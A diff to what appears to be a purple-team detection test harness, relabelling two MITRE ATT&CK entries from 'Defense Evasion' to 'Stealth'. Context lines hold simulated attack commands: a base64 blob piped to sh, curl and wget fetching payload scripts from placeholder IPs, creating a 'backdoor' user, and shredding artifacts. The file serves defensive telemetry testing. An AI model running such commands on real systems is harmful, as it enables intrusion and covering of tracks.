@@ -105,7 +105,7 @@ TECHNIQUES = [
         "variant_argv": [["adduser", "backdoor"], ["useradd", "-m", "svc_update"]],
     },
     {
-        "id": "T1140", "name": "Deobfuscate/Decode Files or Information", "tactic": "Defense Evasion",
+        "id": "T1140", "name": "Deobfuscate/Decode Files or Information", "tactic": "Stealth",
         "command": "echo ZWNobyBwdXJwbGUtdGVhbS1zZWxmdGVzdA== | base64 -d | sh",
         "description": "Decodes a base64 blob and pipes it to a shell (decodes to 'echo purple-team-selftest').",
         "telemetry": "auditd execve: base64 -d (the decoded command itself is hidden inside the pipe)",
@@ -128,7 +128,7 @@ TECHNIQUES = [
         "variant_argv": [["curl", "-s", "-o", "/tmp/payload.sh", "http://203.0.113.7/payload.sh"], ["wget", "http://198.51.100.9/x", "-O", "/dev/shm/x"]],
     },
     {
-        "id": "T1070.004", "name": "Indicator Removal: File Deletion", "tactic": "Defense Evasion",
+        "id": "T1070.004", "name": "Indicator Removal: File Deletion", "tactic": "Stealth",
         # Own directory per run: shred -u renames the file to 000..0, 000..1 in its directory
         # before deleting, and parallel runs in a shared /tmp collide on those names.
         "command": 'D=$(mktemp -d /tmp/purple_artifact.XXXXXX) && echo decoy > "$D/artifact.log" && shred -u "$D/artifact.log"; rmdir "$D"',
